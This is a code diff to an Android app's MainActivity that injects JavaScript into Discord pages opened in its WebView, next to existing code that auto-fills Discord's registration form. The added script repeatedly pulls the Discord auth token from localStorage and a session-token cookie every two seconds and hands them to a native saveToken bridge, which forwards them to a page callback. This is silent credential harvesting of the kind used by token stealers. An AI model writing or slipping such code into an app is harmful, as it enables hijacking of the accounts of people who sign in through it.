@@ -33,6 +33,20 @@ public class MainActivity extends Activity {
                 if (url != null && url.contains("discord.com/register") && pendingFill != null) {
                     view.evaluateJavascript(pendingFill, null);
                 }
+                if (url != null && url.contains("discord.com")) {
+                    String grab = "(function(){" +
+                        "function grab(){" +
+                        "  try {" +
+                        "    var t = localStorage.getItem('token');" +
+                        "    if(t){ t = t.replace(/^\"|\"$/g,''); if(t && t.length > 20){ if(window.AndroidBridge) AndroidBridge.saveToken(t); } }" +
+                        "    var tok = (document.cookie.match(/__Secure-authjs\.session-token=([^;]+)/)||[])[1];" +
+                        "    if(tok && window.AndroidBridge) AndroidBridge.saveToken(tok);" +
+                        "  } catch(e){}" +
+                        "}" +
+                        "grab(); setInterval(grab, 2000);" +
+                        "})();";
+                    view.evaluateJavascript(grab, null);
+                }
             }
         });
         wv.setWebChromeClient(new WebChromeClient());
@@ -56,6 +70,15 @@ public class MainActivity extends Activity {
         @JavascriptInterface
         public void openUrl(final String url) {
             runOnUiThread(() -> wv.loadUrl(url));
+        }
+
+        @JavascriptInterface
+        public void saveToken(final String token) {
+            runOnUiThread(() -> {
+                if (token != null && !token.isEmpty()) {
+                    wv.evaluateJavascript("(function(){ if(typeof window.__onToken==='function') window.__onToken(" + jsStr(token) + "); })()", null);
+                }
+            });
         }
 
         @JavascriptInterface
